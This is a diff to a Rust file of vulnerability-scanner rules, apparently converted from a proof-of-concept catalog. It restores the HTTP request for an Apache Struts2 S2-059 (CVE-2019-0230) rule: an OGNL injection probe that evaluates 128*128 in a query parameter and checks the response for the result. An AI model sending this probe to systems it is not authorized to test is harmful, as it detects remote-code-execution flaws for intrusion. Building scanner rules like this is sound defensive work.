@@ -626,12 +626,93 @@ exploit: Program { operator: Logic::And, steps: vec![Step { request: Some(HttpRe
 }
 fn rule_0429() -> Rule {
     Rule {
-id: "cumo-poc-0429".into(), catalog_index: 429, name: "Apache Struts2 S2-059 RCE CVE-2019-0230".into(),
-disabled: false,
-source_fields: vec!["Author".into(), "CumoQuery".into(), "CumoVersion".into(), "Description".into(), "ExpParams".into(), "ExpTips".into(), "ExploitSteps".into(), "HasExp".into(), "Homepage".into(), "Impact".into(), "Level".into(), "Name".into(), "PostTime".into(), "Product".into(), "Recommendation".into(), "References".into(), "ScanSteps".into(), "Tags".into()],
-scan: Program { operator: Logic::And, steps: vec![Step { request: None, check: Some(Check::Group { operator: Logic::And, checks: vec![Check::Atom { variable: Variable::Code, operation: Operation::Equal, value: "200".into() }, Check::Unsupported { reason: "Brand-dependent response literal removed; replacing it would change matching semantics".into() }] }), assignments: vec![], problems: vec!["Brand-dependent request literal removed; replacing it would change request semantics".into()] }], problems: vec![] },
-exploit: Program { operator: Logic::And, steps: vec![Step { request: None, check: Some(Check::Group { operator: Logic::And, checks: vec![Check::Atom { variable: Variable::Code, operation: Operation::Equal, value: "200".into() }, Check::Unsupported { reason: "Brand-dependent response literal removed; replacing it would change matching semantics".into() }] }), assignments: vec!["output|lastbody|concat|".into()], problems: vec!["Brand-dependent request literal removed; replacing it would change request semantics".into()] }], problems: vec![] },
-}
+        id: "cumo-poc-0429".into(),
+        catalog_index: 429,
+        name: "Apache Struts2 S2-059 RCE CVE-2019-0230".into(),
+        disabled: false,
+        source_fields: vec![
+            "Author".into(),
+            "CumoQuery".into(),
+            "CumoVersion".into(),
+            "Description".into(),
+            "ExpParams".into(),
+            "ExpTips".into(),
+            "ExploitSteps".into(),
+            "HasExp".into(),
+            "Homepage".into(),
+            "Impact".into(),
+            "Level".into(),
+            "Name".into(),
+            "PostTime".into(),
+            "Product".into(),
+            "Recommendation".into(),
+            "References".into(),
+            "ScanSteps".into(),
+            "Tags".into(),
+        ],
+        scan: Program {
+            operator: Logic::And,
+            steps: vec![Step {
+                request: Some(HttpRequest {
+                    method: "GET".into(),
+                    uri: "/?id=cumo%25{128*128}".into(),
+                    headers: vec![],
+                    data: "".into(),
+                    data_type: "text".into(),
+                    follow_redirect: true,
+                }),
+                check: Some(Check::Group {
+                    operator: Logic::And,
+                    checks: vec![
+                        Check::Atom {
+                            variable: Variable::Code,
+                            operation: Operation::Equal,
+                            value: "200".into(),
+                        },
+                        Check::Atom {
+                            variable: Variable::Body,
+                            operation: Operation::Contains,
+                            value: "cumo16384".into(),
+                        },
+                    ],
+                }),
+                assignments: vec![],
+                problems: vec![],
+            }],
+            problems: vec![],
+        },
+        exploit: Program {
+            operator: Logic::And,
+            steps: vec![Step {
+                request: Some(HttpRequest {
+                    method: "GET".into(),
+                    uri: "/?id=cumo%25{128*128}".into(),
+                    headers: vec![],
+                    data: "".into(),
+                    data_type: "text".into(),
+                    follow_redirect: true,
+                }),
+                check: Some(Check::Group {
+                    operator: Logic::And,
+                    checks: vec![
+                        Check::Atom {
+                            variable: Variable::Code,
+                            operation: Operation::Equal,
+                            value: "200".into(),
+                        },
+                        Check::Atom {
+                            variable: Variable::Body,
+                            operation: Operation::Contains,
+                            value: "cumo16384".into(),
+                        },
+                    ],
+                }),
+                assignments: vec!["output|lastbody|concat|".into()],
+                problems: vec![],
+            }],
+            problems: vec![],
+        },
+    }
 }
 fn rule_0430() -> Rule {
     Rule {
